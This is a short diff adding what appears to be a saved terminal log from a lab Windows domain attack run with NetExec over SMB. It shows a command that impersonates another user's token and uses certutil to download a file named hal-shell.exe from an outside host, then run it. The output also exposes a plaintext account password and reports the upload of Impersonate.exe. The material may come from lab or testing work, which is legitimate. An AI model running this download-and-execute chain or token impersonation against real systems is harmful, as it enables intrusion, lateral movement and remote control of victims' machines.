@@ -1,0 +1,7 @@
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "..." -M impersonate -o TOKEN=7 EXEC="cmd.exe /c certutil -urlcache -split -f http://10.200.154.2:8080/hal-shell.exe C:\Windows\Temp\hal-shell.exe & C:\Windows\Temp\hal-shell.exe"
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+IMPERSONATE              10.1.131.22     445    FS01             [*] Uploading Impersonate.exe
+IMPERSONATE              10.1.131.22     445    FS01             [+] Impersonate binary successfully uploaded
+IMPERSONATE              10.1.131.22     445    FS01             [*] Executing cmd.exe /c certutil -urlcache -split -f http://10.200.154.2:8080/hal-shell.exe C:\Windows\Temp\hal-shell.exe & C:\Windows\Temp\hal-shell.exe as NETEXEC/johna
+(trigger rc=124)
